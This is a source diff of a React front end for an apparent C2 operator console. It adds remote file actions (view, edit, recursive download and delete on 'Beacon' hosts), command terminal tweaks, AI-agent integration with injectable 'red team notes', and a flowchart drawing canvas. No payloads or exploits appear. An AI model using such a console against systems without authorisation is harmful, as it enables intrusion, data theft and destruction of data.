           <LineFilter entries={outputs} filter={filter} setFilter={setFilter} nextFilter={nextFilter} setNextFilter={setNextFilter} />
           <div className="terminal" ref={terminalRef} onScroll={onTerminalScroll}>{terminalEntries.map(entry => <div key={entry.id} className={`terminal-entry ${entry.history ? 'history-entry' : ''}`}><div className="cmdline"><span>{entry.history ? '↺' : 'λ'}</span><code>{entry.cmd}</code></div>{entry.status && <div className="task-status">{entry.status}</div>}<pre>{displayOutput(entry)}</pre></div>)}{parallelTaskCount > 0 && <div className="terminal-entry"><div className="cmdline"><span>◌</span><code>并行任务 {parallelTaskCount} 个执行中…</code></div></div>}</div>
           <div className="cmd-input-wrap">
-            {showSuggest && suggestions.length > 0 && <div className="suggestions">{suggestions.map(s => <button key={s} onClick={() => { setInput(s + ' '); setShowSuggest(false) }}>{s}</button>)}</div>}
-            <div className="cmd-input"><span>λ</span><input value={input} placeholder="输入命令，如 ls /tmp、ps、exec id、cd /tmp、proxy start 1080" onChange={e => { setInput(e.target.value); setShowSuggest(true); setHistoryIndex(-1) }} onKeyDown={e => { if (e.key === 'Enter') { runCommand(); setHistoryIndex(-1) } if (e.key === 'ArrowUp') { e.preventDefault(); const next = Math.min(history.length - 1, historyIndex + 1); if (history[next] !== undefined) { setHistoryIndex(next); setInput(history[next]) } } if (e.key === 'ArrowDown') { e.preventDefault(); const next = Math.max(-1, historyIndex - 1); setHistoryIndex(next); setInput(next >= 0 ? history[next] : '') } if (e.key === 'Tab' && suggestions[0]) { e.preventDefault(); setInput(suggestions[0] + ' ') } }} /><button className="primary" onClick={() => runCommand()} disabled={busy}>执行</button><button className="ghost danger" onClick={stopQueue} disabled={stopBusy}>急停</button></div>
+            {showSuggest && input.trim() && suggestions.length > 0 && <div className="suggestions">{suggestions.map(s => <button key={s} onClick={() => { setInput(s + ' '); setShowSuggest(false) }}>{s}</button>)}</div>}
+            <div className="cmd-input"><span>λ</span><input value={input} title="按 ESC 临时隐藏或恢复补全候选" placeholder="输入命令，如 ls /tmp、ps、exec id、cd /tmp、proxy start 1080" onChange={e => { const value = e.target.value; setInput(value); setShowSuggest(value.trim().length > 0); setHistoryIndex(-1) }} onKeyDown={handleCommandInputKeyDown} /><button className="primary" onClick={() => runCommand()} disabled={busy}>执行</button><button className="ghost danger" onClick={stopQueue} disabled={stopBusy}>急停</button></div>
             <div className="hint">Tab 补全 · ↑/↓ 本地命令历史 · 支持连续下发并行任务{parallelTaskCount > 0 ? ` · 并行执行中 ${parallelTaskCount}` : ''} · 正则筛选仅影响显示{queueMsg && <span className="queue-stop-msg"> · {queueMsg}</span>}</div>
           </div>
         </Panel>
@@ -2133,13 +2498,41 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
       </div>
     </div> : tab === 'files' ? <>
       <div className="file-edit-workspace">
-      <Panel title="文件浏览器" eyebrow="DIRECTORY" className="file-panel" right={<div className="quick-buttons"><button className="ghost" onClick={openCreateFile} disabled={busy}>＋ 新建文件</button><label className="file-upload">上传<input type="file" onChange={e => { const file = e.target.files?.[0]; e.target.value = ''; uploadToTarget(file) }} /></label><button className="ghost danger" onClick={openDeleteFile} disabled={!selectedFile?.path || busy}>删除</button><button className="ghost" onClick={() => loadDir(path)} disabled={busy}>刷新</button></div>}>
+      <Panel title="文件浏览器" eyebrow="DIRECTORY" className="file-panel" right={<div className="quick-buttons"><button className="ghost" onClick={openCreateFile} disabled={busy}>＋ 新建文件</button><label className="file-upload">上传<input type="file" onChange={e => { const file = e.target.files?.[0]; e.target.value = ''; uploadToTarget(file) }} /></label><button className="ghost" onClick={() => loadDir(path)} disabled={busy}>刷新</button></div>}>
         <div className="path-row"><button className="ghost" onClick={() => loadDir(path === '/' ? '/' : path.split('/').slice(0, -1).join('/') || '/')}>↑</button><input value={path} onChange={e => setPath(e.target.value)} onKeyDown={e => e.key === 'Enter' && loadDir(path)} /><button className="ghost" onClick={() => loadDir(path)}>打开</button></div>
         <div className="file-list-head"><span></span><span>权限</span><span>用户</span><span>用户组</span><span>名称</span><span>大小</span><span>修改时间</span></div>
-        <div className="file-list">{treeRows.map(entry => <button key={entry.path || entry.name} className={`file-row ${selectedFile?.path === entry.path ? 'active' : ''}`} title={`完整名称：${entry.name}\n路径：${entry.path || entry.name}\n类型：${entry.kind}\n权限：${entry.mode || '—'}\n用户/组：${entry.owner ?? entry.uid ?? '—'} / ${entry.group ?? entry.gid ?? '—'}\n大小：${entry.kind === 'dir' ? 'DIR' : `${entry.size} B`}\n修改时间：${entry.mtime || '—'}`} aria-label={`${entry.name} ${entry.path || ''}`} style={{ paddingLeft: `${15 + entry._depth * 20}px` }} onClick={() => entry.kind === 'dir' ? toggleDir(entry) : openFile(entry)}><span className="file-expander">{entry.kind === 'dir' ? (expandedDirs[entry.path] ? '▾' : '▸') : '·'}</span><span className="file-mode">{entry.mode || '—'}</span><span className="file-owner">{entry.owner ?? entry.uid ?? '—'}</span><span className="file-group">{entry.group ?? entry.gid ?? '—'}</span><span className="file-name" title={`完整名称：${entry.name}\n路径：${entry.path || entry.name}\n类型：${entry.kind}\n权限：${entry.mode || '—'}\n用户/组：${entry.owner ?? entry.uid ?? '—'} / ${entry.group ?? entry.gid ?? '—'}\n大小：${entry.kind === 'dir' ? 'DIR' : `${entry.size} B`}\n修改时间：${entry.mtime || '—'}`}>{entry.name}</span><span className="file-size">{entry.kind === 'dir' ? 'DIR' : `${entry.size} B`}</span><span className="file-time">{entry.mtime?.slice(5, 16) || '—'}</span></button>)}{!treeRows.length && <div className="empty">目录为空或尚未加载</div>}</div>
+        <div className="file-list">{treeRows.map(entry => {
+          const actionOpen = fileActionEntry?.path === entry.path
+          const active = selectedFile?.path === entry.path || actionOpen
+          const rowTitle = `完整名称：${entry.name}\n路径：${entry.path || entry.name}\n类型：${entry.kind}\n权限：${entry.mode || '—'}\n用户/组：${entry.owner ?? entry.uid ?? '—'} / ${entry.group ?? entry.gid ?? '—'}\n大小：${entry.kind === 'dir' ? 'DIR' : `${entry.size} B`}\n修改时间：${entry.mtime || '—'}\n点击查看操作`
+          const toggleActions = () => setFileActionEntry(prev => prev?.path === entry.path ? null : entry)
+          return <React.Fragment key={entry.path || entry.name}>
+            <div className={`file-row ${active ? 'active' : ''}`} role="button" tabIndex={0} title={rowTitle} aria-label={`${entry.name} ${entry.path || ''}`} style={{ paddingLeft: `${15 + entry._depth * 20}px` }} onClick={toggleActions} onKeyDown={e => { if (e.key === 'Enter' || e.key === ' ') { e.preventDefault(); toggleActions() } }}>
+              <span className="file-expander">{entry.kind === 'dir' ? (expandedDirs[entry.path] ? '▾' : '▸') : '·'}</span>
+              <span className="file-mode">{entry.mode || '—'}</span>
+              <span className="file-owner">{entry.owner ?? entry.uid ?? '—'}</span>
+              <span className="file-group">{entry.group ?? entry.gid ?? '—'}</span>
+              <span className="file-name" title={rowTitle}>{entry.name}</span>
+              <span className="file-size">{entry.kind === 'dir' ? 'DIR' : `${entry.size} B`}</span>
+              <span className="file-time">{entry.mtime?.slice(5, 16) || '—'}</span>
+            </div>
+            {actionOpen && <div className="file-row-actions" style={{ marginLeft: `${15 + entry._depth * 20}px` }}>
+              {entry.kind === 'dir' ? <>
+                <button className="ghost" onClick={async () => { setFileActionEntry(null); await toggleDir(entry) }}>{expandedDirs[entry.path] ? '收起' : '展开'}</button>
+                <button className="ghost" onClick={() => { setFileActionEntry(null); downloadEntry(entry) }} disabled={busy} title="递归扫描目录：小目录直接打包，大目录压缩，超大压缩包分片传输；浏览器保存为 ZIP">下载</button>
+                <button className="ghost danger" onClick={() => { setFileActionEntry(null); openDeleteTarget(entry) }}>删除</button>
+              </> : <>
+                <button className="ghost" onClick={() => { setFileActionEntry(null); openFile(entry, 'view') }}>查看</button>
+                <button className="ghost" onClick={() => { setFileActionEntry(null); openFile(entry, 'edit') }}>编辑</button>
+                <button className="ghost" onClick={() => { setFileActionEntry(null); downloadEntry(entry) }} disabled={busy} title="普通文件直接下载，大文件自动分片传输">下载</button>
+                <button className="ghost danger" onClick={() => { setFileActionEntry(null); openDeleteTarget(entry) }}>删除</button>
+              </>}
+            </div>}
+          </React.Fragment>
+        })}{!treeRows.length && <div className="empty">目录为空或尚未加载</div>}</div>
         {fileMsg && <div className="hint">{fileMsg}</div>}
       </Panel>
-      <Panel title={selectedFile ? selectedFile.path : '文件查看 / 编辑'} eyebrow="FILE EDITOR" className="file-editor-panel" right={selectedFile ? <div className="quick-buttons"><button className={fileMode === 'view' ? 'primary' : 'ghost'} onClick={() => setFileMode('view')}>查看</button><button className={fileMode === 'edit' ? 'primary' : 'ghost'} onClick={() => setFileMode('edit')} disabled={selectedFile.binary}>编辑</button><button className="ghost" onClick={downloadSelected} disabled={!selectedFile.path || busy}>下载</button></div> : null}>
+      <Panel title={selectedFile ? selectedFile.path : '文件查看 / 编辑'} eyebrow="FILE EDITOR" className="file-editor-panel" right={selectedFile ? <div className="quick-buttons"><button className={fileMode === 'view' ? 'primary' : 'ghost'} onClick={() => setFileMode('view')}>查看</button><button className={fileMode === 'edit' ? 'primary' : 'ghost'} onClick={() => setFileMode('edit')} disabled={selectedFile.binary}>编辑</button></div> : null}>
         {selectedFile ? <>
           <div className="file-meta"><span title={selectedFile.path}>路径：{selectedFile.path}</span><span>{selectedFile.binary ? 'BINARY' : 'TEXT'}</span><span>{selectedFile.text?.length || 0} chars</span>{fileMode === 'edit' && <span className="warn">编辑模式</span>}</div>
           {fileMode === 'edit' ? <textarea className="file-editor" value={fileEdit} onChange={e => setFileEdit(e.target.value)} spellCheck={false} /> : <pre className="file-viewer">{selectedFile.binary ? `[binary]\n${(selectedFile.content_b64 || '').slice(0, 4000)}` : selectedFile.text}</pre>}
@@ -2148,7 +2541,7 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
         {fileMsg && <div className="hint">{fileMsg}</div>}
       </Panel>
       </div>
-      {deleteFileOpen && <div className="modal-back"><div className="modal file-delete-modal"><div className="modal-head"><div><div className="eyebrow">DELETE REMOTE FILE</div><h2>删除文件</h2><p className="micro">删除后不可恢复，请确认目标路径。</p></div><button className="ghost" onClick={() => setDeleteFileOpen(false)} disabled={deleteFileBusy}>关闭</button></div><div className="file-delete-body"><span>目标路径</span><code>{selectedFile?.path || '—'}</code><p className="caution">该操作会直接在当前 Beacon 上删除目标文件。</p></div><div className="modal-actions"><button className="ghost" onClick={() => setDeleteFileOpen(false)} disabled={deleteFileBusy}>取消</button><button className="ghost danger" onClick={deleteSelectedFile} disabled={deleteFileBusy}>{deleteFileBusy ? '删除中…' : '确认删除'}</button></div></div></div>}
+      {deleteFileOpen && deleteTarget && <div className="modal-back"><div className="modal file-delete-modal"><div className="modal-head"><div><div className="eyebrow">DELETE REMOTE TARGET</div><h2>{deleteTarget.kind === 'dir' ? '删除目录' : '删除文件'}</h2><p className="micro">确认删除吗？删除后不可恢复，请确认目标路径。</p></div><button className="ghost" onClick={() => { setDeleteFileOpen(false); setDeleteTarget(null) }}>关闭</button></div><div className="file-delete-body"><span>目标{deleteTarget.kind === 'dir' ? '目录' : '文件'}</span><code>{deleteTarget.path || '—'}</code><p className="caution">{deleteTarget.kind === 'dir' ? '将递归删除该目录及其内部所有内容。确认后立即关闭弹窗，Beacon 执行成功并返回结果后自动刷新目录。' : '该操作会直接在当前 Beacon 上删除目标文件。确认后立即关闭弹窗，Beacon 执行成功并返回结果后自动刷新目录。'}</p></div><div className="modal-actions"><button className="ghost" onClick={() => { setDeleteFileOpen(false); setDeleteTarget(null) }}>取消</button><button className="ghost danger" onClick={deleteSelectedFile}>确认删除</button></div></div></div>}
       {createFileOpen && <div className="modal-back"><div className="modal file-create-modal"><div className="modal-head"><div><div className="eyebrow">CREATE REMOTE FILE</div><h2>新建文件</h2><p className="micro">在指定目录创建文本文件；同名文件会被覆盖。</p></div><button className="ghost" onClick={() => setCreateFileOpen(false)} disabled={createFileBusy}>关闭</button></div><div className="file-create-body"><label>目标目录 / 路径<input value={createFileDir} onChange={e => setCreateFileDir(e.target.value)} placeholder="例如 /tmp 或 ." /></label><label>文件名<input value={createFileName} onChange={e => setCreateFileName(e.target.value)} placeholder="例如 hello.txt" autoFocus /></label><div className="file-create-preview"><span>完整路径</span><code>{(() => { const dir = (createFileDir.trim() || '.').replace(/\/+$/, ''); const name = createFileName.trim().replace(/^\/+/, ''); return dir === '/' ? `/${name}` : `${dir}/${name}` })()}</code></div><label>文件内容<textarea className="file-create-content" value={createFileContent} onChange={e => setCreateFileContent(e.target.value)} placeholder="输入新文件内容…" spellCheck={false} /></label></div><div className="modal-actions"><button className="ghost" onClick={() => setCreateFileOpen(false)} disabled={createFileBusy}>取消</button><button className="primary" onClick={createTargetFile} disabled={createFileBusy || !createFileName.trim()}>{createFileBusy ? '创建中…' : '创建并写入'}</button></div></div></div>}
     </> : <div className="beacon-control-page">{controlPanel}</div>}
     {quickDialog && <div className="modal-back"><div className="modal quick-action-modal"><div className="modal-head"><div><div className="eyebrow">QUICK COMMAND / {quickDialog.command}</div><h2>{quickDialog.label}</h2><p className="dim">{quickDialog.description}</p></div><button className="ghost" onClick={() => setQuickDialog(null)}>关闭</button></div>
@@ -2273,7 +2666,7 @@ function AIGuide() {
   const [context, setContext] = useState(null)
   const [overrides, setOverrides] = useState(loadGuideOverrides)
   const [loadMsg, setLoadMsg] = useState('')
-  const [template, setTemplate] = useState(() => localStorage.getItem('pyexec_ai_guide_template') || AI_GUIDE_TEXT)
+  const [template, setTemplate] = useState(() => localStorage.getItem('pyexec_ai_guide_template_v2') || AI_GUIDE_TEXT)
   const [draft, setDraft] = useState(template)
   const [editing, setEditing] = useState(false)
   const [markdownMode, setMarkdownMode] = useState(true)
@@ -2304,11 +2697,11 @@ function AIGuide() {
   const guideValue = (key) => String(overrides[key] ?? context?.[key] ?? AI_GUIDE_DEFAULT[key.toUpperCase()] ?? '')
   const clearGuideOverrides = () => { setOverrides({}); localStorage.removeItem('pyexec_ai_guide_context'); setSaveMsg('已清空手填动态值，重新使用客户端自动获取值') }
   const startEdit = () => { setDraft(template); setEditing(true); setMarkdownMode(false); setSaveMsg('') }
-  const saveEdit = () => { setTemplate(draft); localStorage.setItem('pyexec_ai_guide_template', draft); setEditing(false); setSaveMsg('教程模板已保存') }
+  const saveEdit = () => { setTemplate(draft); localStorage.setItem('pyexec_ai_guide_template_v2', draft); setEditing(false); setSaveMsg('教程模板已保存') }
   const cancelEdit = () => { setDraft(template); setEditing(false) }
-  const resetTemplate = () => { setDraft(AI_GUIDE_TEXT); setTemplate(AI_GUIDE_TEXT); localStorage.removeItem('pyexec_ai_guide_template'); setSaveMsg('已恢复默认教程') }
+  const resetTemplate = () => { setDraft(AI_GUIDE_TEXT); setTemplate(AI_GUIDE_TEXT); localStorage.removeItem('pyexec_ai_guide_template_v2'); setSaveMsg('已恢复默认教程') }
   return <div className="page ai-guide-page">
-    <header className="page-head"><div><div className="eyebrow">AI INTEGRATION MANUAL</div><h1>AI 教程<span>_</span></h1><p>自动填入当前服务端地址和端口；Token 不会由接口返回，请在下方手动填写。</p>{loadMsg && <span className="hint">动态上下文加载失败：{loadMsg}</span>}{saveMsg && <span className="hint">{saveMsg}</span>}</div>
+    <header className="page-head"><div><div className="eyebrow">AI INTEGRATION MANUAL</div><h1>AI 教程<span>_</span></h1><p>已更新至当前版本：覆盖文件内存执行、访问日志、端口转发、上线校验、插件 ID 与流程图功能说明；自动填入当前服务端地址和端口，Token 不会由接口返回。</p>{loadMsg && <span className="hint">动态上下文加载失败：{loadMsg}</span>}{saveMsg && <span className="hint">{saveMsg}</span>}</div>
       <div className="ai-guide-actions">{editing ? <><button className="ghost" onClick={resetTemplate}>恢复默认</button><button className="ghost" onClick={cancelEdit}>取消</button><button className="primary" onClick={saveEdit}>保存教程</button></> : <><button className="ghost" onClick={() => setMarkdownMode(prev => !prev)}>{markdownMode ? '显示原文' : 'Markdown 渲染'}</button><button className="ghost" onClick={startEdit}>编辑教程</button><CopyButton text={text}>复制 AI 教程</CopyButton></>}</div>
     </header>
     <Panel title="动态上下文" eyebrow="AUTO FILL / MANUAL OVERRIDE" right={<button className="ghost" onClick={clearGuideOverrides}>清空手填值</button>}>
@@ -2752,6 +3145,7 @@ function Notebooks() {
   const [message, setMessage] = useState('')
   const [busy, setBusy] = useState(false)
   const [deleteArmed, setDeleteArmed] = useState(false)
+  const [viewMode, setViewMode] = useState('notebook')
   const auth = () => ({ 'X-Client-Key': sessionStorage.getItem('pyexec_token') || '' })
   const request = async (url, options = {}) => {
     const res = await fetch(url, { ...options, headers: { ...auth(), ...(options.headers || {}) } })
@@ -2809,7 +3203,9 @@ function Notebooks() {
   const redteamItems = items.filter(item => item.category === 'redteam')
   const notebookRow = (item) => <button key={item.id} className={`notebook-item ${item.id === selectedId ? 'active' : ''} ${item.category === 'redteam' ? 'redteam' : ''}`} onClick={() => openNotebook(item)}><strong>{item.title || (item.category === 'redteam' ? '未命名红队笔记' : '未命名记事本')}</strong><small>{item.updated_at?.slice(0, 16) || ''}{item.category === 'redteam' && item.ai_skill ? ' · AI SKILL' : ''}</small></button>
   return <div className="page notebook-page">
-    <header className="page-head"><div><div className="eyebrow">LOCAL NOTEBOOK</div><h1>记事本<span>_</span></h1><p>标准记事本与红队笔记分区保存；红队笔记可注入 AI Agent 作为技能。</p>{message && <span className="hint">{message}</span>}</div><button className="primary" onClick={() => setCreateOpen(true)} disabled={busy}>＋ 新建</button></header>
+    <header className="page-head"><div><div className="eyebrow">LOCAL NOTEBOOK / DRAWING</div><h1>记事本与绘图<span>_</span></h1><p>标准记事本、红队笔记与流程图 / 网络拓扑绘图统一管理；绘图每秒自动保存。</p>{message && <span className="hint">{message}</span>}</div>{viewMode === 'notebook' ? <button className="primary" onClick={() => setCreateOpen(true)} disabled={busy}>＋ 新建</button> : <span className="micro">绘图每秒自动保存</span>}</header>
+    <div className="notebook-mode-bar"><button className={viewMode === 'notebook' ? 'active' : ''} onClick={() => setViewMode('notebook')}>记事本</button><button className={viewMode === 'drawing' ? 'active' : ''} onClick={() => setViewMode('drawing')}>绘图</button></div>
+    {viewMode === 'notebook' ? <>
     <div className="notebook-layout">
       <Panel title="记事本列表" eyebrow="DOCUMENTS" className="notebook-list-panel" right={<span className="micro">{items.length}</span>}>
         <div className="notebook-split">
@@ -2827,7 +3223,1680 @@ function Notebooks() {
       </Panel>
     </div>
     {createOpen && <div className="modal-back"><div className="modal notebook-create-modal"><div className="modal-head"><div><div className="eyebrow">NEW DOCUMENT</div><h2>新建什么？</h2><p className="micro">普通记事本用于日常记录；红队笔记可被 AI Agent 当作技能读取。</p></div><button className="ghost" onClick={() => setCreateOpen(false)}>关闭</button></div><div className="notebook-create-options"><button onClick={() => createNotebook('standard')}><strong>标准记事本</strong><span>普通 Markdown 文本记录</span></button><button className="redteam" onClick={() => createNotebook('redteam')}><strong>红队笔记</strong><span>可注入 AI Agent 作为红队 Skill</span></button></div></div></div>}
+    </> : <DrawingWorkspace />}
   </div>
+}
+
+const FLOW_CANVAS_W = 2400
+const FLOW_CANVAS_H = 1600
+const FLOW_GRID = 24
+const FLOW_CANVAS_MARGIN = 768
+const FLOW_MIN_ZOOM = 0.35
+const FLOW_MAX_ZOOM = 2.5
+const DRAWING_BG = '#000000'
+const DRAWING_DEFAULT_COLOR = '#ff3b3b'
+const FLOW_BASIC_TOOLS = [
+  ['select', '移动/拖动'],
+  ['pen', '画笔'],
+  ['eraser', '橡皮'],
+  ['text', '文字'],
+  ['edge', '自动连线'],
+]
+const FLOW_SHAPE_TOOLS = [
+  ['node_rect', '流程框'],
+  ['node_roundrect', '圆角框'],
+  ['node_diamond', '判定菱形'],
+  ['node_ellipse', '起止圆形'],
+  ['node_database', '数据库'],
+  ['node_parallelogram', '输入/输出'],
+  ['node_hexagon', '网络节点'],
+]
+const FLOW_SHAPES = {
+  node_rect: { w: 192, h: 96, label: '流程', fontSize: 18 },
+  node_roundrect: { w: 192, h: 96, label: '步骤', fontSize: 18 },
+  node_diamond: { w: 192, h: 120, label: '判断', fontSize: 17 },
+  node_ellipse: { w: 180, h: 96, label: '开始 / 结束', fontSize: 16 },
+  node_database: { w: 180, h: 120, label: '数据库', fontSize: 17 },
+  node_parallelogram: { w: 204, h: 96, label: '输入 / 输出', fontSize: 16 },
+  node_hexagon: { w: 192, h: 104, label: '网络节点', fontSize: 17 },
+}
+
+const drawingUid = (prefix) => `${prefix}_${Date.now().toString(36)}_${Math.random().toString(36).slice(2, 7)}`
+const drawingSnap = (value) => Math.round(Number(value || 0) / FLOW_GRID) * FLOW_GRID
+const drawingClamp = (value, min, max) => Math.max(min, Math.min(max, value))
+const drawingRgba = (hex, alpha = 1) => {
+  const value = String(hex || '').replace('#', '')
+  let r = 255
+  let g = 59
+  let b = 59
+  if (value.length === 3) {
+    r = parseInt(value[0] + value[0], 16)
+    g = parseInt(value[1] + value[1], 16)
+    b = parseInt(value[2] + value[2], 16)
+  } else if (value.length === 6) {
+    r = parseInt(value.slice(0, 2), 16)
+    g = parseInt(value.slice(2, 4), 16)
+    b = parseInt(value.slice(4, 6), 16)
+  }
+  if (![r, g, b].every(Number.isFinite)) return `rgba(255, 59, 59, ${alpha})`
+  return `rgba(${r}, ${g}, ${b}, ${alpha})`
+}
+const createFlowScene = (width = FLOW_CANVAS_W, height = FLOW_CANVAS_H) => ({
+  version: 1,
+  canvas: { w: width, h: height },
+  nodes: [],
+  edges: [],
+  strokes: [],
+  baseImage: '',
+  baseImageX: 0,
+  baseImageY: 0,
+  baseImageW: width,
+  baseImageH: height,
+})
+const normalizeFlowScene = (raw) => {
+  const scene = raw && typeof raw === 'object' ? raw : {}
+  const canvasW = Math.max(FLOW_GRID * 4, Number(scene.canvas?.w) || FLOW_CANVAS_W)
+  const canvasH = Math.max(FLOW_GRID * 4, Number(scene.canvas?.h) || FLOW_CANVAS_H)
+  return {
+    version: 1,
+    canvas: { w: canvasW, h: canvasH },
+    nodes: Array.isArray(scene.nodes) ? scene.nodes.filter(node => node && typeof node === 'object' && node.id).map(node => ({
+      ...node,
+      id: String(node.id),
+      type: String(node.type || 'node_rect'),
+      x: Number(node.x) || 0,
+      y: Number(node.y) || 0,
+      w: Math.max(24, Number(node.w) || 192),
+      h: Math.max(24, Number(node.h) || 96),
+      text: String(node.text ?? ''),
+      color: node.color || DRAWING_DEFAULT_COLOR,
+      fontSize: Number(node.fontSize) || 18,
+    })) : [],
+    edges: Array.isArray(scene.edges) ? scene.edges.filter(edge => edge && typeof edge === 'object' && edge.id && edge.from && edge.to).map(edge => ({
+      ...edge,
+      id: String(edge.id),
+      from: String(edge.from),
+      to: String(edge.to),
+      label: String(edge.label ?? ''),
+      color: edge.color || DRAWING_DEFAULT_COLOR,
+    })) : [],
+    strokes: Array.isArray(scene.strokes) ? scene.strokes.filter(stroke => stroke && Array.isArray(stroke.points)).map(stroke => ({
+      ...stroke,
+      color: stroke.color || DRAWING_DEFAULT_COLOR,
+      width: Math.max(1, Number(stroke.width) || 4),
+      points: stroke.points.filter(pt => Array.isArray(pt) && pt.length >= 2).map(pt => [Number(pt[0]) || 0, Number(pt[1]) || 0]),
+    })) : [],
+    baseImage: typeof scene.baseImage === 'string' ? scene.baseImage : '',
+    baseImageX: Number.isFinite(Number(scene.baseImageX)) ? Number(scene.baseImageX) : 0,
+    baseImageY: Number.isFinite(Number(scene.baseImageY)) ? Number(scene.baseImageY) : 0,
+    baseImageW: Number(scene.baseImageW) || canvasW,
+    baseImageH: Number(scene.baseImageH) || canvasH,
+  }
+}
+const drawingRoundRectPath = (ctx, x, y, w, h, radius) => {
+  const r = Math.min(radius, w / 2, h / 2)
+  ctx.beginPath()
+  ctx.moveTo(x + r, y)
+  ctx.lineTo(x + w - r, y)
+  ctx.quadraticCurveTo(x + w, y, x + w, y + r)
+  ctx.lineTo(x + w, y + h - r)
+  ctx.quadraticCurveTo(x + w, y + h, x + w - r, y + h)
+  ctx.lineTo(x + r, y + h)
+  ctx.quadraticCurveTo(x, y + h, x, y + h - r)
+  ctx.lineTo(x, y + r)
+  ctx.quadraticCurveTo(x, y, x + r, y)
+  ctx.closePath()
+}
+const traceFlowShape = (ctx, node) => {
+  const { x, y, w, h, type } = node
+  if (type === 'node_roundrect') {
+    drawingRoundRectPath(ctx, x, y, w, h, 18)
+    return
+  }
+  if (type === 'node_diamond') {
+    ctx.beginPath()
+    ctx.moveTo(x + w / 2, y)
+    ctx.lineTo(x + w, y + h / 2)
+    ctx.lineTo(x + w / 2, y + h)
+    ctx.lineTo(x, y + h / 2)
+    ctx.closePath()
+    return
+  }
+  if (type === 'node_ellipse') {
+    ctx.beginPath()
+    ctx.ellipse(x + w / 2, y + h / 2, w / 2, h / 2, 0, 0, Math.PI * 2)
+    return
+  }
+  if (type === 'node_database') {
+    const ry = Math.min(18, h * 0.18)
+    const cx = x + w / 2
+    ctx.beginPath()
+    ctx.moveTo(x, y + ry)
+    ctx.lineTo(x, y + h - ry)
+    ctx.ellipse(cx, y + h - ry, w / 2, ry, 0, Math.PI, 0, true)
+    ctx.lineTo(x + w, y + ry)
+    ctx.ellipse(cx, y + ry, w / 2, ry, 0, 0, Math.PI, true)
+    ctx.closePath()
+    return
+  }
+  if (type === 'node_parallelogram') {
+    const offset = Math.min(24, w * 0.14)
+    ctx.beginPath()
+    ctx.moveTo(x + offset, y)
+    ctx.lineTo(x + w, y)
+    ctx.lineTo(x + w - offset, y + h)
+    ctx.lineTo(x, y + h)
+    ctx.closePath()
+    return
+  }
+  if (type === 'node_hexagon') {
+    const offset = Math.min(28, w * 0.16)
+    ctx.beginPath()
+    ctx.moveTo(x + offset, y)
+    ctx.lineTo(x + w - offset, y)
+    ctx.lineTo(x + w, y + h / 2)
+    ctx.lineTo(x + w - offset, y + h)
+    ctx.lineTo(x + offset, y + h)
+    ctx.lineTo(x, y + h / 2)
+    ctx.closePath()
+    return
+  }
+  ctx.beginPath()
+  ctx.rect(x, y, w, h)
+}
+const flowNodeCenter = (node) => ({ x: node.x + node.w / 2, y: node.y + node.h / 2 })
+const flowSideAnchor = (node, side) => {
+  if (side === 'top') return { x: node.x + node.w / 2, y: node.y }
+  if (side === 'bottom') return { x: node.x + node.w / 2, y: node.y + node.h }
+  if (side === 'left') return { x: node.x, y: node.y + node.h / 2 }
+  return { x: node.x + node.w, y: node.y + node.h / 2 }
+}
+const flowNearestSide = (node, target) => {
+  let best = 'left'
+  let bestDistance = Infinity
+  for (const side of ['left', 'right', 'top', 'bottom']) {
+    const anchor = flowSideAnchor(node, side)
+    const distance = Math.hypot(anchor.x - target.x, anchor.y - target.y)
+    if (distance < bestDistance) {
+      bestDistance = distance
+      best = side
+    }
+  }
+  return best
+}
+const flowDedupePoints = (points) => points.filter((point, index) => index === 0 || Math.hypot(point.x - points[index - 1].x, point.y - points[index - 1].y) > 0.5)
+const flowOrthogonalPoints = (start, startSide, end, endSide) => {
+  const startHorizontal = startSide === 'left' || startSide === 'right'
+  const endHorizontal = endSide === 'left' || endSide === 'right'
+  let points
+  if (startHorizontal && endHorizontal) {
+    const midX = (start.x + end.x) / 2
+    points = [start, { x: midX, y: start.y }, { x: midX, y: end.y }, end]
+  } else if (!startHorizontal && !endHorizontal) {
+    const midY = (start.y + end.y) / 2
+    points = [start, { x: start.x, y: midY }, { x: end.x, y: midY }, end]
+  } else if (startHorizontal) {
+    points = [start, { x: end.x, y: start.y }, end]
+  } else {
+    points = [start, { x: start.x, y: end.y }, end]
+  }
+  return flowDedupePoints(points)
+}
+const flowAutoSides = (from, to) => {
+  const fromCenter = flowNodeCenter(from)
+  const toCenter = flowNodeCenter(to)
+  const dx = toCenter.x - fromCenter.x
+  const dy = toCenter.y - fromCenter.y
+  if (Math.abs(dx) >= Math.abs(dy)) {
+    return { fromSide: dx >= 0 ? 'right' : 'left', toSide: dx >= 0 ? 'left' : 'right' }
+  }
+  return { fromSide: dy >= 0 ? 'bottom' : 'top', toSide: dy >= 0 ? 'top' : 'bottom' }
+}
+const flowEdgeGeometry = (edge, nodeMap) => {
+  const from = nodeMap.get(edge.from)
+  const to = nodeMap.get(edge.to)
+  if (!from || !to) return null
+  const fromSide = edge.fromSide || flowAutoSides(from, to).fromSide
+  const start = flowSideAnchor(from, fromSide)
+  const toSide = flowNearestSide(to, start)
+  const end = flowSideAnchor(to, toSide)
+  return { start, end, fromSide, toSide, points: flowOrthogonalPoints(start, fromSide, end, toSide) }
+}
+const flowPolylineMidpoint = (points) => {
+  if (!points?.length) return { x: 0, y: 0 }
+  let total = 0
+  for (let i = 1; i < points.length; i += 1) total += Math.hypot(points[i].x - points[i - 1].x, points[i].y - points[i - 1].y)
+  if (!total) return { ...points[0] }
+  let remaining = total / 2
+  for (let i = 1; i < points.length; i += 1) {
+    const dx = points[i].x - points[i - 1].x
+    const dy = points[i].y - points[i - 1].y
+    const length = Math.hypot(dx, dy)
+    if (remaining <= length) {
+      const t = length ? remaining / length : 0
+      return { x: points[i - 1].x + dx * t, y: points[i - 1].y + dy * t }
+    }
+    remaining -= length
+  }
+  return { ...points[points.length - 1] }
+}
+const flowPointSegmentDistance = (px, py, ax, ay, bx, by) => {
+  const dx = bx - ax
+  const dy = by - ay
+  if (!dx && !dy) return Math.hypot(px - ax, py - ay)
+  const t = Math.max(0, Math.min(1, ((px - ax) * dx + (py - ay) * dy) / (dx * dx + dy * dy)))
+  return Math.hypot(px - (ax + dx * t), py - (ay + dy * t))
+}
+const flowWrapText = (ctx, text, maxWidth) => {
+  const lines = []
+  for (const paragraph of String(text || '').split('\n')) {
+    if (!paragraph) { lines.push(''); continue }
+    let line = ''
+    for (const char of paragraph) {
+      const test = line + char
+      if (line && ctx.measureText(test).width > maxWidth) {
+        lines.push(line)
+        line = char
+      } else {
+        line = test
+      }
+    }
